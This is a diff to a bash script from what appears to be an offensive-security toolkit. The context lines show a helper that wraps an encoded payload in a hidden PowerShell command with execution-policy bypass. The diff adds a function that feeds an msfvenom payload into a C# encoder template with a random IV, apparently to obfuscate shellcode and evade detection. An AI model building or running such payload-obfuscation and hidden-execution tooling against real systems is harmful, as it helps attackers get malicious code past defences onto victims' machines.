@@ -177,8 +177,7 @@ encode_powershell() {
         powershell_cmd="start /b powershell -ep bypass -w hidden -nop -nol -noni -ec $encoded_string"
     else
         powershell_cmd="powershell -ep bypass -w hidden -nop -nol -noni -ec $encoded_string"
-    fi    
-
+    fi
     echo "$powershell_cmd"
 }
 
@@ -191,4 +190,22 @@ decode_powershell() {
     local decoded_string=""
     decoded_string=$(echo "$encoded_string" | base64 --decode | iconv -f UTF-16LE -t UTF-8)
     echo "$decoded_string"    
+}
+
+encode_msfvenom_xor_csharp() {
+    if [[ ! -f "$payload_output" ]]; then
+        echo "Payload output not found"
+        return 1
+    fi
+    echo "Using payload file $payload_output"
+    payload=$(cat $payload_output)
+    cp $SCRIPTDIR/../cs/Encoder.cs .
+    ivSeed=$(head -c 16 /dev/urandom | xxd -p | sed 's/../0x&, /g' | sed 's/, $//')
+    payload=$(escape_sed "$payload")
+    sed -E -i "s/\{payload\}/$payload/g" Encoder.cs
+    sed -E -i "s/\{ivSeed\}/$ivSeed/g" Encoder.cs
+    if [[ -z $encoded_payload_output ]]; then
+        encoded_payload_output="encoded_$payload_output"
+    fi
+    dotnet run Encoder.cs "$encoded_payload_output"
 }
